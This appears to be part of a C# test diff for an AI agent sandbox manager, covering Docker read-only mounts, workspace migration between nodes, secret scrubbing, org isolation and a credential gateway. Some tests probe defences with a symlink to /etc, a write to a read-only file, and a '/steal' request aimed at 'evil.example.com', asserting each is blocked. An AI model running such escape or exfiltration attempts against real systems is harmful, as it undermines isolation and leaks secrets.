+        await using var mgrA = AgentSandboxManager.TryCreate(binding, tmp, new JsonDirAgentThreadStore(sharedThreads), new LocalFileStore(sharedFiles), "node-alpha")!;
+        await using var mgrB = AgentSandboxManager.TryCreate(binding, tmp, new JsonDirAgentThreadStore(sharedThreads), new LocalFileStore(sharedFiles), "node-beta")!;
+
+        try
+        {
+            // 1. Node A acquires real container with baked setup_script & readonly seed files
+            var acqA = await mgrA.AcquireAsync("DockerBuilder", threadKey, profile);
+            Assert.True(acqA.Created);
+
+            // Verify preinstalled file baked by setup_script is present
+            var preCheck = await acqA.Sandbox.ExecAsync(new SandboxExecRequest("cat /etc/aorg-preinstalled.txt && printf '|%s' \"$AORG_STAGE\""));
+            Assert.Equal(0, preCheck.ExitCode);
+            Assert.Contains("preinstalled-v1", preCheck.Stdout);
+            Assert.Contains("docker-e2e", preCheck.Stdout);
+
+            // Verify seed file & readonly enforcement inside container (both file APIs AND kernel :ro bind mount against sandbox_exec!)
+            Assert.Equal("seeded-in-docker", await acqA.Sandbox.ReadFileTextAsync("seed/README.txt"));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.WriteFileTextAsync("seed/README.txt", "overwrite"));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.DeleteFileAsync("seed"));
+            var execRoTamper = await acqA.Sandbox.ExecAsync(new SandboxExecRequest("echo tampered > /workspace/seed/README.txt 2>&1"));
+            Assert.NotEqual(0, execRoTamper.ExitCode);
+            Assert.Equal("seeded-in-docker", await acqA.Sandbox.ReadFileTextAsync("seed/README.txt"));
+
+            var lnRes = await acqA.Sandbox.ExecAsync(new SandboxExecRequest("ln -s /etc etc_link"));
+            Assert.Equal(0, lnRes.ExitCode);
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.ReadFileTextAsync("etc_link/hosts"));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.ListFilesAsync("etc_link"));
+            await acqA.Sandbox.ExecAsync(new SandboxExecRequest("rm -f etc_link"));
+
+            // Verify maxBytes check enforced inside container
+            await acqA.Sandbox.WriteFileTextAsync("big.txt", new string('x', 500));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.ReadFileBytesAsync("big.txt", maxBytes: 100));
+
+            // 2. Agent installs a workspace-local Python package into $PIP_TARGET (/workspace/.aorg-tools/pip)
+            var installRes = await acqA.Sandbox.ExecAsync(new SandboxExecRequest(
+                "mkdir -p \"$PIP_TARGET/my_migrated_pkg\" && printf 'def greet(): return \"from-node-alpha\"\\n' > \"$PIP_TARGET/my_migrated_pkg/__init__.py\" && python3 -c \"import my_migrated_pkg; print(my_migrated_pkg.greet())\""));
+            Assert.Equal(0, installRes.ExitCode);
+            Assert.Contains("from-node-alpha", installRes.Stdout);
+            await acqA.Sandbox.WriteFileTextAsync("work/state.txt", "checkpoint-42");
+
+            // 3. Snapshot on Node A -> destroy Node A's container AND named volume completely (simulating full node loss!)
+            var snap = await acqA.Sandbox.SnapshotAsync();
+            Assert.NotNull(snap.WorkspaceArchiveFileId);
+            await acqA.Sandbox.DestroyAsync(purgeWorkspace: false);
+            var volName = snap.Metadata!["volume"];
+            using (var rmVol = System.Diagnostics.Process.Start("docker", $"volume rm -f {volName}"))
+                rmVol?.WaitForExit(10000);
+
+            // 4. Node B picks up the same (agent, threadKey) -> hydrates /workspace from [files] -> runs installed package!
+            var acqB = await mgrB.AcquireAsync("DockerBuilder", threadKey, profile);
+            Assert.True(acqB.Hydrated);
+            Assert.Equal(1, acqB.Lease.MigrationCount);
+            Assert.Equal("checkpoint-42", await acqB.Sandbox.ReadFileTextAsync("work/state.txt"));
+
+            var runOnB = await acqB.Sandbox.ExecAsync(new SandboxExecRequest("python3 -c \"import my_migrated_pkg; print(my_migrated_pkg.greet())\""));
+            Assert.Equal(0, runOnB.ExitCode);
+            Assert.Contains("from-node-alpha", runOnB.Stdout);
+        }
+        finally
+        {
+            await mgrB.DestroyAsync("DockerBuilder", threadKey, purgeWorkspace: true);
+            if (Directory.Exists(tmp)) ForceDeleteDir(tmp);
+        }
+    }
+
+    [Fact]
+    public async Task Pr152ReviewRegressions_FailClosed_PostMergeScrub_ABAMigration_SymlinkMode_OrgScope_Gateway_And_UnifiedAudit()
+    {
+        var tmp = Path.Combine(Path.GetTempPath(), $"aorg-pr152-reg-{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tmp);
+        const string secretEnv = "AORG_PR152_SCRUB_SECRET";
+        Environment.SetEnvironmentVariable(secretEnv, "never-leak-this-secret");
+        try
+        {
+            // 1. local_dir fails closed on ExecAsync under deny_all when trust_local_exec is not opted in
+            var untrustedProfile = new SandboxProfileEntry(
+                "strict",
+                Egress: "deny_all",
+                Env: new Dictionary<string, string> { [secretEnv] = "explicit-in-profile-must-still-be-scrubbed" },
+                Credentials: [new SandboxCredentialRuleEntry("gh", ["api.github.com"], "Authorization", "Bearer", secretEnv)]);
+            var untrustedBinding = new SandboxBindingEntry("local_dir", Path.Combine(tmp, "untrusted"),
+                Profiles: new Dictionary<string, SandboxProfileEntry> { ["strict"] = untrustedProfile });
+            await using (var uMgr = AgentSandboxManager.TryCreate(untrustedBinding, tmp, new InMemoryAgentThreadStore(), null)!)
+            {
+                var uAcq = await uMgr.AcquireAsync("Coder", "t-untrusted", untrustedProfile);
+                await Assert.ThrowsAsync<SandboxException>(() => uAcq.Sandbox.ExecAsync(new SandboxExecRequest("echo hi")));
+            }
+
+            // 2. With trust_local_exec=true, secret_env is scrubbed EVEN when placed in profile.Env
+            var trustedBindingA = new SandboxBindingEntry("local_dir", Path.Combine(tmp, "node-a"),
+                WorkspaceArchive: "filestore",
+                Profiles: new Dictionary<string, SandboxProfileEntry> { ["strict"] = untrustedProfile },
+                Options: new Dictionary<string, string> { ["trust_local_exec"] = "true" });
+            var trustedBindingB = trustedBindingA with { RootDir = Path.Combine(tmp, "node-b") };
+            var sharedThreads = new JsonDirAgentThreadStore(Path.Combine(tmp, "threads"));
+            var sharedFiles = new LocalFileStore(Path.Combine(tmp, "files"));
+
+            await using var mgrA = AgentSandboxManager.TryCreate(trustedBindingA, tmp, sharedThreads, sharedFiles, "node-a", orgScope: "OrgAlpha")!;
+            await using var mgrB = AgentSandboxManager.TryCreate(trustedBindingB, tmp, new JsonDirAgentThreadStore(Path.Combine(tmp, "threads")), new LocalFileStore(Path.Combine(tmp, "files")), "node-b", orgScope: "OrgAlpha")!;
+            await using var mgrOtherOrg = AgentSandboxManager.TryCreate(trustedBindingA, tmp, new JsonDirAgentThreadStore(Path.Combine(tmp, "threads")), new LocalFileStore(Path.Combine(tmp, "files")), "node-a", orgScope: "OrgBeta")!;
+
+            var acqA = await mgrA.AcquireAsync("Coder", "t-aba", untrustedProfile);
+            var envCheck = await acqA.Sandbox.ExecAsync(new SandboxExecRequest(
+                OperatingSystem.IsWindows() ? $"echo %{secretEnv}%" : $"printf '%s' \"${secretEnv}\""));
+            Assert.DoesNotContain("never-leak-this-secret", envCheck.Stdout);
+            Assert.DoesNotContain("explicit-in-profile", envCheck.Stdout);
+
+            // 3. A -> B -> A stale local workspace replacement + internal symlink & Unix +x permission preservation
+            await acqA.Sandbox.WriteFileTextAsync("version.txt", "from-node-a");
+            await acqA.Sandbox.WriteFileTextAsync("bin/tool.sh", "#!/bin/sh\necho exec-ok\n");
+            if (!OperatingSystem.IsWindows())
+            {
+                File.SetUnixFileMode(
+                    Path.Combine(acqA.Sandbox.Workdir, "bin/tool.sh"),
+                    UnixFileMode.UserRead | UnixFileMode.UserWrite | UnixFileMode.UserExecute | UnixFileMode.GroupRead | UnixFileMode.GroupExecute);
+                File.CreateSymbolicLink(Path.Combine(acqA.Sandbox.Workdir, "version-link.txt"), "version.txt");
+            }
+            await acqA.Sandbox.SnapshotAsync();
+
+            // Node B hydrates, mutates version.txt, and snapshots a newer generation
+            var acqB = await mgrB.AcquireAsync("Coder", "t-aba", untrustedProfile);
+            Assert.True(acqB.Hydrated);
+            Assert.Equal("from-node-a", await acqB.Sandbox.ReadFileTextAsync("version.txt"));
+            if (!OperatingSystem.IsWindows())
+            {
+                var linkInfo = new FileInfo(Path.Combine(acqB.Sandbox.Workdir, "version-link.txt"));
+                Assert.Equal("version.txt", linkInfo.LinkTarget);
+                var mode = File.GetUnixFileMode(Path.Combine(acqB.Sandbox.Workdir, "bin/tool.sh"));
+                Assert.True((mode & UnixFileMode.UserExecute) != 0, "Executable permission bit should survive archive hydration");
+            }
+            await acqB.Sandbox.WriteFileTextAsync("version.txt", "from-node-b-v2");
+            await acqB.Sandbox.WriteFileTextAsync("only-b.txt", "fresh-from-b");
+            await acqB.Sandbox.SnapshotAsync();
+
+            // Return to Node A (which STILL has stale local workspace from gen 1!) -> must re-hydrate gen 2!
+            var acqA2 = await mgrA.AcquireAsync("Coder", "t-aba", untrustedProfile);
+            Assert.True(acqA2.Hydrated);
+            Assert.Equal("from-node-b-v2", await acqA2.Sandbox.ReadFileTextAsync("version.txt"));
+            Assert.Equal("fresh-from-b", await acqA2.Sandbox.ReadFileTextAsync("only-b.txt"));
+
+            // 4. Org scope isolation: OrgBeta gets a completely distinct sandbox ID and cannot read OrgAlpha's workspace
+            var acqBeta = await mgrOtherOrg.AcquireAsync("Coder", "t-aba", untrustedProfile);
+            Assert.NotEqual(acqA.Lease.SandboxId, acqBeta.Lease.SandboxId);
+            await Assert.ThrowsAsync<SandboxException>(() => acqBeta.Sandbox.ReadFileTextAsync("version.txt"));
+
+            // 5. Unified manager audit stream surfaces proxy egress_deny events + HTTPS Credential Gateway rejects unlisted host & bad token
+            var proxyProfile = new SandboxProfileEntry(
+                "gw",
+                Egress: "proxy_only",
+                AllowedHosts: ["api.github.com"],
+                Credentials: [new SandboxCredentialRuleEntry("github", ["api.github.com"], "Authorization", "Bearer", secretEnv)]);
+            var proxyBinding = new SandboxBindingEntry("local_dir", Path.Combine(tmp, "proxy-node"),
+                Profiles: new Dictionary<string, SandboxProfileEntry> { ["gw"] = proxyProfile },
+                Options: new Dictionary<string, string> { ["trust_local_exec"] = "true" });
+            await using var pMgr = AgentSandboxManager.TryCreate(proxyBinding, tmp, new InMemoryAgentThreadStore(), null)!;
+            var pAcq = await pMgr.AcquireAsync("GwAgent", "t-gw", proxyProfile);
+            var gwUrl = (await pAcq.Sandbox.ExecAsync(new SandboxExecRequest(
+                OperatingSystem.IsWindows() ? "echo %AORG_CRED_GATEWAY_GITHUB%" : "printf '%s' \"$AORG_CRED_GATEWAY_GITHUB\""))).Stdout.Trim();
+            var gwTok = (await pAcq.Sandbox.ExecAsync(new SandboxExecRequest(
+                OperatingSystem.IsWindows() ? "echo %AORG_CRED_GATEWAY_TOKEN%" : "printf '%s' \"$AORG_CRED_GATEWAY_TOKEN\""))).Stdout.Trim();
+            Assert.Contains("/_aorg_gateway/github", gwUrl);
+            Assert.NotEmpty(gwTok);
+
+            using var http = new HttpClient();
+            using var badTokReq = new HttpRequestMessage(HttpMethod.Get, $"{gwUrl}/user");
+            badTokReq.Headers.TryAddWithoutValidation("X-Aorg-Proxy-Token", "wrong-token");
+            badTokReq.Headers.TryAddWithoutValidation("X-Aorg-Target-Host", "api.github.com");
+            using var badTokResp = await http.SendAsync(badTokReq);
+            Assert.Equal(HttpStatusCode.ProxyAuthenticationRequired, badTokResp.StatusCode);
+
+            using var badHostReq = new HttpRequestMessage(HttpMethod.Get, $"{gwUrl}/steal");
+            badHostReq.Headers.TryAddWithoutValidation("X-Aorg-Proxy-Token", gwTok);
+            badHostReq.Headers.TryAddWithoutValidation("X-Aorg-Target-Host", "evil.example.com");
+            using var badHostResp = await http.SendAsync(badHostReq);
+            Assert.Equal(HttpStatusCode.Forbidden, badHostResp.StatusCode);
+            Assert.Contains(pMgr.GetAuditEvents("GwAgent", "t-gw"), e => e.Kind == "egress_deny");
+
+            // 6. Cloud provider fail-closed egress enforcement check
+            var acaBinding = new SandboxBindingEntry("aca_sandbox",
+                Options: new Dictionary<string, string> { ["endpoint"] = "http://127.0.0.1:9" },
+                Profiles: new Dictionary<string, SandboxProfileEntry> { ["strict"] = untrustedProfile });
+            await using var acaMgr = AgentSandboxManager.TryCreate(acaBinding, tmp, new InMemoryAgentThreadStore(), null)!;
+            await Assert.ThrowsAsync<SandboxException>(() => acaMgr.AcquireAsync("CloudCoder", "t-aca", untrustedProfile));
+        }
+        finally
+        {
+            Environment.SetEnvironmentVariable(secretEnv, null);
+            ForceDeleteDir(tmp);
+        }
+    }
+
+    [Fact]
+    public async Task DockerSandbox_LivePostgres_LiveAzurite_E2E()
+    {
+        if (Environment.GetEnvironmentVariable("AUTOORG_RUN_EMULATORS") != "1" || !IsContainerEngineAvailable())
+            return;
+
+        PostgresPersistence.Register();
+        AzureStoragePersistence.Register();
+
+        const string postgresConn = "Host=127.0.0.1;Port=15432;Database=autoorg;Username=autoorg;Password=autoorg";
+        const string azuriteConn =
+            "DefaultEndpointsProtocol=http;AccountName=devstoreaccount1;" +
+            "AccountKey=Eby8vdM02xNOcqFlqUwJPLlmEtlCDXJ1OUzFT50uSRZ6IFsuFq2UVErCz4I6tq/K1SZFPTOtr/KBHBeksoGMGw==;" +
+            "BlobEndpoint=http://127.0.0.1:11000/devstoreaccount1;" +
+            "QueueEndpoint=http://127.0.0.1:11001/devstoreaccount1;" +
+            "TableEndpoint=http://127.0.0.1:11002/devstoreaccount1;";
+
+        var runId = Guid.NewGuid().ToString("N")[..8];
+        var profile = new SandboxProfileEntry($"pgaz-{runId}", Image: "docker.io/library/python:3.12-alpine", Egress: "deny_all");
+        var binding = new SandboxBindingEntry("docker", SnapshotOnIdle: false, WorkspaceArchive: "filestore",
+            Profiles: new Dictionary<string, SandboxProfileEntry> { [profile.Name] = profile });
+
+        var threadsA = new PostgresAgentThreadStore(postgresConn);
+        var filesA = new AzureBlobFileStore(azuriteConn, $"sbx-e2e-{runId}");
+        var threadsB = new PostgresAgentThreadStore(postgresConn);
+        var filesB = new AzureBlobFileStore(azuriteConn, $"sbx-e2e-{runId}");
+
+        await using var mgrA = AgentSandboxManager.TryCreate(binding, null, threadsA, filesA, "pg-node-1")!;
+        await using var mgrB = AgentSandboxManager.TryCreate(binding, null, threadsB, filesB, "pg-node-2")!;
+        var threadKey = $"live-pg-az-{runId}";
+
+        try
+        {
+            var acqA = await mgrA.AcquireAsync("CloudAgent", threadKey, profile);
+            await acqA.Sandbox.WriteFileTextAsync("artifact.json", "{\"owner\":\"pg-node-1\",\"ok\":true}");
+            var snap = await acqA.Sandbox.SnapshotAsync();
+            Assert.NotNull(snap.WorkspaceArchiveFileId);
+
+            // Destroy container + volume on Node 1
+            await acqA.Sandbox.DestroyAsync(purgeWorkspace: false);
+            using (var rmVol = System.Diagnostics.Process.Start("docker", $"volume rm -f {snap.Metadata!["volume"]}"))
+                rmVol?.WaitForExit(10000);
+
+            // Node 2 reads lease from real PostgreSQL and hydrates archive from real Azurite Blob Storage!
+            var acqB = await mgrB.AcquireAsync("CloudAgent", threadKey, profile);
+            Assert.True(acqB.Hydrated);
+            Assert.Equal(1, acqB.Lease.MigrationCount);
+            Assert.Equal("{\"owner\":\"pg-node-1\",\"ok\":true}", await acqB.Sandbox.ReadFileTextAsync("artifact.json"));
+        }
+        finally
+        {
+            await mgrB.DestroyAsync("CloudAgent", threadKey, purgeWorkspace: true);
+        }
+    }
+}
